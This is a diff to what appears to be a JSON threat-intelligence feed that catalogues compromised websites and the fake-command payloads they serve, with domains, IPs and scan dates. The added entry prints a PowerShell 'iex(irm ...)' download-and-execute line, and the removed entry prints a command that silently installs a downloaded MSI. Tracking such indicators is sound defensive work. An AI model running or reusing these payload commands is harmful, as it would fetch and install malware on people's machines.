@@ -1,5 +1,36 @@
 [
   {
+    "UrlDomain": "www.heenacreation.co.in",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "103.133.215.148"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29948418",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxhj2gf801d20omlrnrnekb2",
+    "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
+  },
+  {
     "UrlDomain": "www.krishnahaveli.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -11297,24 +11328,5 @@
     ],
     "ReportId": "cmx695fsj0ats0oml527ogzff",
     "ScannedAt": "2026-12-02T14:59:54.342000+00:00"
-  },
-  {
-    "UrlDomain": "bauaban.com",
-    "DeliveryUrl": [
-      "stratuta.com"
-    ],
-    "PayloadUrl": [
-      "https://stratuta.com/x"
-    ],
-    "IP": [
-      "2.57.137.2"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://stratuta.com/x"
-    ],
-    "ReportId": "cmx634rz80and0omlx2a48cj6",
-    "ScannedAt": "2026-12-02T12:11:25.782000+00:00"
   }
 ]
